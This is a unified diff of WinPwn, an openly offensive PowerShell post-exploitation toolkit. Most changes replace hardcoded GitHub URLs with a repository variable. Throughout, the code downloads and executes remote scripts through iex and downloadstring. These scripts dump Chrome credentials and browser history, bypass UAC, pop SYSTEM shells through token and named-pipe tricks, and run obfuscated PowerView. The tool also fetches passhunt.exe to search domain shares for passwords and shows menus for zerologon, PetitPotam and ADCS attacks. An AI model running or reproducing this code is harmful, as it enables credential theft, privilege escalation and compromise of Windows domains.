+   if(!$consoleoutput){if ($IPV6){Write-Host 'IPv6 enabled, thats another vulnerability (mitm6)'; echo "IPv6 enabled, check all interfaces for the specific NIC" >> "$currentPath\Vulnerabilities\IPv6_Enabled.txt" }}else{if ($IPV6){Write-Host 'IPv6 enabled, thats another vulnerability (mitm6)'; echo "IPv6 enabled, check all interfaces for the specific NIC"}}
 	 
-	 Write-Host -ForegroundColor Yellow '-------> Collecting installed Software informations'
-	 if(!$consoleoutput){Get-Installedsoftware -Property DisplayVersion,InstallDate | out-string -Width 4096 >> "$currentPath\LocalRecon\InstalledSoftwareAll.txt"}else{Get-Installedsoftware -Property DisplayVersion,InstallDate | out-string -Width 4096}
+   Write-Host -ForegroundColor Yellow '-------> Collecting installed Software informations'
+   if(!$consoleoutput){Get-Installedsoftware -Property DisplayVersion,InstallDate | out-string -Width 4096 >> "$currentPath\LocalRecon\InstalledSoftwareAll.txt"}else{Get-Installedsoftware -Property DisplayVersion,InstallDate | out-string -Width 4096}
          
-	 iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Invoke-Vulmap.ps1')
-	 Write-Host -ForegroundColor Yellow '-------> Checking if Software is outdated and therefore vulnerable / exploitable'
-	 if(!$consoleoutput){Invoke-Vulmap | out-string -Width 4096 >> "$currentPath\Vulnerabilities\VulnerableSoftware.txt"}else{Invoke-Vulmap | out-string -Width 4096}
+   iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Invoke-Vulmap.ps1')
+   Write-Host -ForegroundColor Yellow '-------> Checking if Software is outdated and therefore vulnerable / exploitable'
+   if(!$consoleoutput){Invoke-Vulmap | out-string -Width 4096 >> "$currentPath\Vulnerabilities\VulnerableSoftware.txt"}else{Invoke-Vulmap | out-string -Width 4096}
         
             
      # Collecting more information
@@ -1315,9 +1646,9 @@ function Generalrecon{
      }
      Write-Host -ForegroundColor Yellow '-------> Checking sensitive registry entries..'
      If (Test-Path -Path 'Registry::HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon')
-	 {
-	  if(!$consoleoutput){reg query "HKLM\SOFTWARE\Microsoft\Windows NT\Currentversion\Winlogon" >> "$currentPath\LocalRecon\Winlogon.txt"}else{reg query "HKLM\SOFTWARE\Microsoft\Windows NT\Currentversion\Winlogon"}
-	 }
+   {
+    if(!$consoleoutput){reg query "HKLM\SOFTWARE\Microsoft\Windows NT\Currentversion\Winlogon" >> "$currentPath\LocalRecon\Winlogon.txt"}else{reg query "HKLM\SOFTWARE\Microsoft\Windows NT\Currentversion\Winlogon"}
+   }
      
      if(!$consoleoutput){
      If (Test-Path -Path 'Registry::HKEY_LOCAL_MACHINE\SYSTEM\Current\ControlSet\Services\SNMP'){reg query "HKLM\SYSTEM\Current\ControlSet\Services\SNMP" >> "$currentPath\LocalRecon\SNMPParameters.txt"}
@@ -1347,71 +1678,71 @@ function Generalrecon{
      
      if(!$consoleoutput){Get-Childitem -Path C:\inetpub\ -Include web.config -File -Recurse -ErrorAction SilentlyContinue >> "$currentPath\Vulnerabilities\webconfigfiles.txt"}else{Get-Childitem -Path C:\inetpub\ -Include web.config -File -Recurse -ErrorAction SilentlyContinue}
 	    
-	 Write-Host -ForegroundColor Yellow '-------> List running tasks'
+   Write-Host -ForegroundColor Yellow '-------> List running tasks'
      if(!$consoleoutput){Get-WmiObject -Query "Select * from Win32_Process" | where {$_.Name -notlike "svchost*"} | Select Name, Handle, @{Label="Owner";Expression={$_.GetOwner().User}} | ft -AutoSize >> "$currentPath\LocalRecon\RunningTasks.txt"}else{Get-WmiObject -Query "Select * from Win32_Process" | where {$_.Name -notlike "svchost*"} | Select Name, Handle, @{Label="Owner";Expression={$_.GetOwner().User}} | ft -AutoSize}
 
      Write-Host -ForegroundColor Yellow '-------> Checking for usable credentials (cmdkey /list)'
      if(!$consoleoutput){cmdkey /list >> "$currentPath\Vulnerabilities\SavedCredentials.txt"}else{cmdkey /list} # runas /savecred /user:WORKGROUP\Administrator "\\10.XXX.XXX.XXX\SHARE\evil.exe"
-     }
 }
+
 
 # Looking for Event logs via  djhohnsteins c# eventlog parser ported to powershell
 function Powershellsensitive
 {
     Param (
-[Switch]
-$consoleoutput,
-[Switch]
-$noninteractive   
-)
+    [Switch]
+    $consoleoutput,
+    [Switch]
+    $noninteractive   
+  )
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
-	Write-Host -ForegroundColor Yellow '-------> Parsing Event logs for sensitive Information:'
-    iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Invoke-EventLogparser.ps1')
-	if(!$consoleoutput){
+  Write-Host -ForegroundColor Yellow '-------> Parsing Event logs for sensitive Information:'
+    iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Invoke-EventLogparser.ps1')
+  if(!$consoleoutput){
     [EventLogParser.EventLogHelpers]::Parse4104Events("$currentPath\LocalRecon\EventLog4013SensitiveInformations.txt","5")
-	[EventLogParser.EventLogHelpers]::Parse4103Events()
-	Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational'; ID=4104} | Select-Object -Property Message | Select-String -Pattern 'SecureString' >> "$currentPath\LocalRecon\Powershell_Logs.txt" 
+    [EventLogParser.EventLogHelpers]::Parse4103Events()
+    Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational'; ID=4104} | Select-Object -Property Message | Select-String -Pattern 'SecureString' >> "$currentPath\LocalRecon\Powershell_Logs.txt" 
     if (isadmin){[EventLogParser.EventLogHelpers]::Parse4688Events()}
     }
     else
     {
         [EventLogParser.EventLogHelpers]::Parse4104Events(" ","5")
-	    [EventLogParser.EventLogHelpers]::Parse4103Events()
-	    Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational'; ID=4104} | Select-Object -Property Message | Select-String -Pattern 'SecureString' 
+      [EventLogParser.EventLogHelpers]::Parse4103Events()
+      Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational'; ID=4104} | Select-Object -Property Message | Select-String -Pattern 'SecureString' 
         if (isadmin){[EventLogParser.EventLogHelpers]::Parse4688Events()}
     }
 }
 
 function Dotnet{
    Param (
-[Switch]
-$consoleoutput,
-[Switch]
-$noninteractive   
-)
+    [Switch]
+    $consoleoutput,
+    [Switch]
+    $noninteractive   
+  )
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     Write-Host -ForegroundColor Yellow '-------> Searching for .NET Services on this system:'
     #Lee Christensen's .NET Binary searcher
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Get-DotNetServices.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Get-DotNetServices.ps1')
     if(!$consoleoutput){Get-DotNetServices  >> "$currentPath\LocalRecon\DotNetBinaries.txt"}else{Get-DotNetServices}
 }
 
 function Morerecon{
     Param (
-[Switch]
-$consoleoutput,
-[Switch]
-$noninteractive   
-)
+    [Switch]
+    $consoleoutput,
+    [Switch]
+    $noninteractive   
+  )
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     if (isadmin)
     {
         
         # P0wersploits local recon function
-        IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Get-ComputerDetails.ps1')
+        IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Get-ComputerDetails.ps1')
     
         Write-Host -ForegroundColor Yellow '-------> Dumping general computer information '
         if(!$consoleoutput){Get-ComputerDetails >> "$currentPath\LocalRecon\Computerdetails.txt"}else{Get-ComputerDetails}
@@ -1425,11 +1756,11 @@ function Sensitivefiles{
     $consoleoutput,
     [Switch]
     $noninteractive   
-)    
+  )    
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     # obfuscated + string replaced p0werview
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/find-interesting.ps1')
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/find-interesting.ps1')
     if(!$consoleoutput){
         Write-Host -ForegroundColor Yellow 'Looking for interesting files:'
         try{Find-InterestingFile -Path 'C:\' >> "$currentPath\LocalRecon\InterestingFiles.txt"}catch{Write-Host ":-("}
@@ -1459,11 +1790,11 @@ function Sensitivefiles{
 
 function Browserpwn{
     Param (
-   [Switch]
+    [Switch]
     $consoleoutput,
     [Switch]
     $noninteractive   
-)
+  )
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     $chrome = "yes"
@@ -1471,7 +1802,7 @@ function Browserpwn{
     if ($chrome -eq "yes" -or $chrome -eq "y" -or $chrome -eq "Yes" -or $chrome -eq "Y")
     {
         # Lee Christensen's Chrome-Dump Script
-        iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Get-ChromeDump.ps1')
+        iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Get-ChromeDump.ps1')
         try
         {
             Install-SqlLiteAssembly
@@ -1500,7 +1831,7 @@ function Browserpwn{
     if ($browserinfos -eq "yes" -or $browserinfos -eq "y" -or $browserinfos -eq "Yes" -or $browserinfos -eq "Y")
     {
         # Stolen from Steve Borosh @rvrsh3ll
-        IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Get-BrowserInformation.ps1')
+        IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Get-BrowserInformation.ps1')
         if(!$consoleoutput){Get-BrowserInformation | out-string -Width 4096 >> "$currentPath\LocalRecon\AllBrowserHistory.txt"}else{Get-BrowserInformation | out-string -Width 4096}
     }
 }
@@ -1525,13 +1856,13 @@ function Get-IndexedFiles
      Try {
      $con.Open("Provider=Search.CollatorDSO;Extended Properties='Application=Windows';")}
      Catch {
-     "[-] Indexed file search provider not available";Break
+      "[-] Indexed file search provider not available";Break
      }
      $rs.Open("SELECT System.ItemPathDisplay FROM SYSTEMINDEX WHERE System.FileName LIKE '" + $pattern + "' " , $con)
     
      While(-Not $rs.EOF){
-     $rs.Fields.Item("System.ItemPathDisplay").Value
-     $rs.MoveNext()
+      $rs.Fields.Item("System.ItemPathDisplay").Value
+      $rs.MoveNext()
      }
      }
 }
@@ -1539,11 +1870,11 @@ function Get-IndexedFiles
 function Dotnetsearch
 {
     Param (
-   [Switch]
+    [Switch]
     $consoleoutput,
     [Switch]
     $noninteractive   
-)
+  )
     # Copied from https://gist.github.com/TheWover/49c5cfd0bbcd4b6c54eb1bb29812ce6e
     Param([parameter(Mandatory=$true,
        HelpMessage="Directory to search for .NET Assemblies in.")]
@@ -1614,20 +1945,20 @@ __        ___       ____
         Write-Host -ForegroundColor Green '2. Bind System Shell using CreateProcess! '
         Write-Host -ForegroundColor Green '3. Pop System Shell using NamedPipe Impersonation! '
         Write-Host -ForegroundColor Green '4. Bind System Shell using UsoClient DLL load!'
-	Write-Host -ForegroundColor Green '5. Pop System Shell using Token Manipulation!'
-        Write-Host -ForegroundColor Green '6. Exit. '
+    Write-Host -ForegroundColor Green '5. Pop System Shell using Token Manipulation!'
+        Write-Host -ForegroundColor Green '6. Go back '
         Write-Host "================ WinPwn ================"
         $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
         Switch ($masterquestion) 
         {
-             1{iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/CreateProcess/Get-CreateProcessSystem.ps1')}
-             2{iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/CreateProcess/Get-CreateProcessSystemBind.ps1')}
-             3{iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/NamedPipe/NamedPipeSystem.ps1')}
-             4{iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/UsoDLL/Get-UsoClientDLLSystem.ps1')}
-	     5{iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/TokenManipulation/Get-WinlogonTokenSystem.ps1');Get-WinLogonTokenSystem}
+             1{iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Get-System-Techniques/master/CreateProcess/Get-CreateProcessSystem.ps1')}
+             2{iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Get-System-Techniques/master/CreateProcess/Get-CreateProcessSystemBind.ps1')}
+             3{iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Get-System-Techniques/master/NamedPipe/NamedPipeSystem.ps1')}
+             4{iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Get-System-Techniques/master/UsoDLL/Get-UsoClientDLLSystem.ps1')}
+       5{iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Get-System-Techniques/master/TokenManipulation/Get-WinlogonTokenSystem.ps1');Get-WinLogonTokenSystem}
        }
     }
- While ($masterquestion -ne 6)
+  While ($masterquestion -ne 6)
 
 }
 
@@ -1663,17 +1994,17 @@ __        ___       ____
     {
         if ($technique -eq "ccmstp")
         {
-            iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/uaccmstp.ps1')
+            iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/uaccmstp.ps1')
             uaccmstp -BinFile $command
         }
         elseif($technique -eq "magic")
         {
-            iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/uacmagic.ps1')
+            iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/uacmagic.ps1')
             uacmagic -BinPath $command
         }
         elseif ($technique -eq "DiskCleanup")
         {
-            iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/diskcleanupuac.ps1')
+            iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/diskcleanupuac.ps1')
             DiskCleanupBypass -command $command
         }
         return
@@ -1686,24 +2017,24 @@ __        ___       ____
         Write-Host -ForegroundColor Green '2. UAC Bypass ccmstp technique, specify Binary! '
         Write-Host -ForegroundColor Green '3. DiskCleanup UAC Bypass, specify Binary! '
         Write-Host -ForegroundColor Green '4. DccwBypassUAC technique, only cmd shell pop up!'
-        Write-Host -ForegroundColor Green '5. Exit. '
+        Write-Host -ForegroundColor Green '5. Go back '
         Write-Host "================ WinPwn ================"
         $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
         Switch ($masterquestion) 
         {
-             1{$command = Read-Host -Prompt 'Enter the Command or executable PATH to execute:';iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/uacmagic.ps1'); uacmagic -BinPath $command}
-             2{$command = Read-Host -Prompt 'Enter the Command or executable PATH to execute:';iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/uaccmstp.ps1');uaccmstp -BinFile $command}
-             3{$command = Read-Host -Prompt 'Enter the Command or executable PATH to execute:';iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/diskcleanupuac.ps1');DiskCleanupBypass -command $command}
-             4{$command = Read-Host -Prompt 'Enter the Command or executable PATH to execute:';iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/dccuac.ps1')}
+             1{$command = Read-Host -Prompt 'Enter the Command or executable PATH to execute:';iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/uacmagic.ps1'); uacmagic -BinPath $command}
+             2{$command = Read-Host -Prompt 'Enter the Command or executable PATH to execute:';iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/uaccmstp.ps1');uaccmstp -BinFile $command}
+             3{$command = Read-Host -Prompt 'Enter the Command or executable PATH to execute:';iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/diskcleanupuac.ps1');DiskCleanupBypass -command $command}
+             4{$command = Read-Host -Prompt 'Enter the Command or executable PATH to execute:';iex(new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/dccuac.ps1')}
        }
     }
- While ($masterquestion -ne 5)
+  While ($masterquestion -ne 5)
 
 }
 
 function Passhunt
 {
-<#
+  <#
         .DESCRIPTION
         Search for hashed or cleartext passwords on the local system or on the domain using Dionachs passhunt.
         Author: @S3cur3Th1sSh1t
@@ -1725,39 +2056,60 @@ function Passhunt
     )
     pathcheck
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
-    # P0werspl0its p0werview obfuscated + string replaced
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewdevobfs.ps1')
-
+    
         if ($domain)
         {
-            Write-Host -ForegroundColor Yellow 'Collecting active Windows Servers from the domain...'
-            $ActiveServers = breviaries -Ping -OperatingSystem "Windows Server*"
-            $ActiveServers.dnshostname >> "$currentPath\DomainRecon\activeservers.txt"
-
-            IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewobfs.ps1')
-            Write-Host -ForegroundColor Yellow 'Searching for Shares on the found Windows Servers...'
-            brainstorm -ComputerFile "$currentPath\DomainRecon\activeservers.txt" -NoPing -CheckShareAccess | Out-File -Encoding ascii "$currentPath\DomainRecon\found_shares.txt"
-             
-            $shares = Get-Content "$currentPath\DomainRecon\found_shares.txt"
-            $testShares = foreach ($line in $shares){ echo ($line).Split(' ')[0]}
-
-            Write-Host -ForegroundColor Yellow 'Starting Passhunt.exe for all found shares.'
-	    if (!(test-path $currentPath\passhunt.exe))
-	    {
-                [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-                Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/passhunt.exe' -Outfile $currentPath\passhunt.exe
+            if (!(Test-Path("$currentPath\DomainRecon\Windows_Servers.txt")))
+            {
+                Searchservers
             }
-	    foreach ($line in $shares)
+
+            if (!(Test-Path("$currentPath\DomainRecon\found_shares.txt")))
+            {
+                IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/viewobfs.ps1')
+                Write-Host -ForegroundColor Yellow 'Searching for Shares on the found Windows Servers...'
+                brainstorm -ComputerFile "$currentPath\DomainRecon\Windows_Servers.txt" -NoPing -CheckShareAccess | Out-File -Encoding ascii "$currentPath\DomainRecon\found_shares.txt"
+                 
+                $shares = Get-Content "$currentPath\DomainRecon\found_shares.txt"
+                $testShares = foreach ($line in $shares){ echo ($line).Split(' ')[0]}
+                $testShares > "$currentPath\DomainRecon\found_shares.txt"
+            }
+            else
+            {
+                $testShares = Get-Content -Path "$currentPath\DomainRecon\found_shares.txt"
+            }
+            Write-Host -ForegroundColor Yellow 'Starting Passhunt.exe for all found shares.'
+		if (!(test-path $currentPath\passhunt.exe))
+		{
+			if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+			{
+				Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/passhunt.exe' -Outfile $currentPath\passhunt.exe
+			}
+			else
+			{
+				Invoke-WebRequest -Uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/passhunt.exe -Outfile $currentPath\passhunt.exe
+			}
+		}
+		foreach ($line in $testShares)
                 {
                     cmd /c start powershell -Command "$currentPath\passhunt.exe -s $line -r '(password|passwort|passwd| -p | -p=| -pw |
- -pw=|pwd)' -t .doc,.xls,.xml,.txt,.csv,.config,.ini,.vbs,.vbscript,.bat,.pl,.asp,.sh,.php,.inc,.conf,.cfg,.msg,.inf,.reg,.cmd,.lo
-g,.lst,.dat,.cnf,.py,.aspx,.aspc,.c,.cfm,.cgi,.htm,.html,.jhtml,.js,.json,.jsa,.jsp,.nsf,.phtml,.shtml;"
+        -pw=|pwd)' -t .doc,.xls,.xml,.txt,.csv,.config,.ini,.vbs,.vbscript,.bat,.pl,.asp,.sh,.php,.inc,.conf,.cfg,.msg,.inf,.reg,.cmd,.lo
+      g,.lst,.dat,.cnf,.py,.aspx,.aspc,.c,.cfm,.cgi,.htm,.html,.jhtml,.js,.json,.jsa,.jsp,.nsf,.phtml,.shtml;"
                 } 
        }
         if ($local)
         {
-            [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-            if (!(test-path $currentPath\passhunt.exe)){Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/passhunt.exe' -Outfile $currentPath\passhunt.exe}
+            if (!(test-path $currentPath\passhunt.exe))
+			{
+				if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+				{
+					Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/passhunt.exe' -Outfile $currentPath\passhunt.exe
+				}
+				else
+				{
+					Invoke-WebRequest -Uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/passhunt.exe -Outfile $currentPath\passhunt.exe
+				}
+			}
             
             cmd /c start powershell -Command "$currentPath\passhunt.exe"
             $sharepasshunt = "yes"
@@ -1769,27 +2121,46 @@ g,.lst,.dat,.cnf,.py,.aspx,.aspc,.c,.cfm,.cgi,.htm,.html,.jhtml,.js,.json,.jsa,.
                 foreach ($line in $shares)
                 {
                     cmd /c start powershell -Command "$currentPath\passhunt.exe -s $line -r '(password|passwort|passwd| -p | -p=| -pw |
- -pw=|pwd)' -t .doc,.xls,.xml,.txt,.csv,.config,.ini,.vbs,.vbscript,.bat,.pl,.asp,.sh,.php,.inc,.conf,.cfg,.msg,.inf,.reg,.cmd,.lo
-g,.lst,.dat,.cnf,.py,.aspx,.aspc,.c,.cfm,.cgi,.htm,.html,.jhtml,.js,.json,.jsa,.jsp,.nsf,.phtml,.shtml;"
+          -pw=|pwd)' -t .doc,.xls,.xml,.txt,.csv,.config,.ini,.vbs,.vbscript,.bat,.pl,.asp,.sh,.php,.inc,.conf,.cfg,.msg,.inf,.reg,.cmd,.lo
+        g,.lst,.dat,.cnf,.py,.aspx,.aspc,.c,.cfm,.cgi,.htm,.html,.jhtml,.js,.json,.jsa,.jsp,.nsf,.phtml,.shtml;"
                 } 
                                   
             }
         }
         else
         {
-            [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-            Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/passhunt.exe' -Outfile $currentPath\passhunt.exe
+            if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+			{
+				Invoke-WebRequest -Uri 'https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/passhunt.exe' -Outfile $currentPath\passhunt.exe
+			}
+			else
+			{
+				Invoke-WebRequest -Uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/passhunt.exe -Outfile $currentPath\passhunt.exe
+			}
             cmd /c start powershell -Command "$currentPath\passhunt.exe -r '(password|passwort|passwd| -p | -p=| -pw |
- -pw=|pwd)' -t .doc,.xls,.xml,.txt,.csv,.config,.ini,.vbs,.vbscript,.bat,.pl,.asp,.sh,.php,.inc,.conf,.cfg,.msg,.inf,.reg,.cmd,.lo
-g,.lst,.dat,.cnf,.py,.aspx,.aspc,.c,.cfm,.cgi,.htm,.html,.jhtml,.js,.json,.jsa,.jsp,.nsf,.phtml,.shtml;"
+      -pw=|pwd)' -t .doc,.xls,.xml,.txt,.csv,.config,.ini,.vbs,.vbscript,.bat,.pl,.asp,.sh,.php,.inc,.conf,.cfg,.msg,.inf,.reg,.cmd,.lo
+    g,.lst,.dat,.cnf,.py,.aspx,.aspc,.c,.cfm,.cgi,.htm,.html,.jhtml,.js,.json,.jsa,.jsp,.nsf,.phtml,.shtml;"
         }
+
+}
+
+function Searchservers
+{
+    pathcheck
+    $currentPath = (Get-Item -Path ".\" -Verbose).FullName
+
+    # P0werspl0its p0werview obfuscated + string replaced
+    IEX (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/viewdevobfs.ps1')
+    Write-Host -ForegroundColor Yellow 'Collecting active Windows Servers from the domain...'
+    $ActiveServers = breviaries -Ping -OperatingSystem "Windows Server*"
+    $ActiveServers.dnshostname >> "$currentPath\DomainRecon\Windows_Servers.txt"
 
 }
 
 
 function Domainreconmodules
 {
-<#
+  <#
         .DESCRIPTION
         All domain recon scripts are executed here.
         Author: @S3cur3Th1sSh1t
@@ -1812,7 +2183,6 @@ function Domainreconmodules
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
     
-    IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/viewdevobfs.ps1')
     @'
 
              
@@ -1829,7 +2199,8 @@ __        ___       ____
     {
         reconAD
         generaldomaininfo -noninteractive 
-        sharphound 
+        sharphound -noninteractive 
+        IEX($viewdevobfs)
         Find-InterestingDomainShareFile >> "$currentPath\DomainRecon\InterestingDomainshares.txt"
         shareenumeration
         powerSQL -noninteractive
@@ -1842,12 +2213,13 @@ __        ___       ____
         printercheck -noninteractive
         RBCD-Check -noninteractive
         GPORemoteAccessPolicy -noninteractive
-	    Snaffler -noninteractive
+      Snaffler -noninteractive
         return;
     }
     elseif($noninteractive -and $consoleoutput)
     {
         generaldomaininfo -noninteractive -consoleoutput
+        IEX($viewdevobfs)
         Find-InterestingDomainShareFile
         shareenumeration -consoleoutput
         powerSQL -noninteractive -consoleoutput
@@ -1858,7 +2230,7 @@ __        ___       ____
         printercheck -noninteractive -consoleoutput
         RBCD-Check -noninteractive -consoleoutput
         GPORemoteAccessPolicy -noninteractive -consoleoutput
-	    Snaffler -noninteractive -consoleoutput
+      Snaffler -noninteractive -consoleoutput
         return;
     }
     
@@ -1876,18 +2248,28 @@ __        ___       ____
         Write-Host -ForegroundColor Green '9. Search for MS17-10 vulnerable Windows Servers in the domain! '
         Write-Host -ForegroundColor Green '10. Check Domain Network-Shares for cleartext passwords! '
         Write-Host -ForegroundColor Green '11. Check domain Group policies for common misconfigurations using Grouper2! '
-        Write-Host -ForegroundColor Green '12. Search for bluekeep vulnerable Windows Systems in the domain! '
-        Write-Host -ForegroundColor Green '13. Search for potential vulnerable web apps (low hanging fruits)! '
-        Write-Host -ForegroundColor Green '14. Check remote system groups via GPO Mapping! '
-        Write-Host -ForegroundColor Green '15. Search for Systems with Admin-Access to pwn them! '
-	Write-Host -ForegroundColor Green '16. Search for printers / potential vulns! '
-	Write-Host -ForegroundColor Green '17. Search for Resource-Based Constrained Delegation attack paths! '
-	Write-Host -ForegroundColor Green '18. Enumerate remote access policies through group policy! '
-        Write-Host -ForegroundColor Green '19. Check all DCs for zerologon vulnerability! '
-	Write-Host -ForegroundColor Green '20. Check users for empty passwords! '
-	Write-Host -ForegroundColor Green '21. Check username=password combinations! '
-        Write-Host -ForegroundColor Green '22. Get network interface IPs of all domain systems via IOXIDResolver! '
-        Write-Host -ForegroundColor Green '23. Exit. '
+        Write-Host -ForegroundColor Green '12. Check domain Group policies for common misconfigurations using Grouper3! '
+        Write-Host -ForegroundColor Green '13. Search for bluekeep vulnerable Windows Systems in the domain! '
+        Write-Host -ForegroundColor Green '14. Search for potential vulnerable web apps (low hanging fruits)! '
+        Write-Host -ForegroundColor Green '15. Check remote system groups via GPO Mapping! '
+        Write-Host -ForegroundColor Green '16. Search for Systems with Admin-Access to pwn them! '
+    Write-Host -ForegroundColor Green '17. Search for printers / potential vulns! '
+    Write-Host -ForegroundColor Green '18. Search for Resource-Based Constrained Delegation attack paths! '
+    Write-Host -ForegroundColor Green '19. Enumerate remote access policies through group policy! '
+        Write-Host -ForegroundColor Green '20. Check all DCs for zerologon vulnerability! '
+    Write-Host -ForegroundColor Green '21. Check users for empty passwords! '
+    Write-Host -ForegroundColor Green '22. Check username=password combinations! '
+        Write-Host -ForegroundColor Green '23. Get network interface IPs of all domain systems via IOXIDResolver! '
+        Write-Host -ForegroundColor Green '24. Get the ADCS server(s) and templates + ESC8 Check! '
+        Write-Host -ForegroundColor Green '25. Search for vulnerable Domain Systems - RBCD via Petitpotam + LDAP relay!'
+        Write-Host -ForegroundColor Green '26. Check the ADCS Templates for Privilege Escalation vulnerabilities via Certify!'
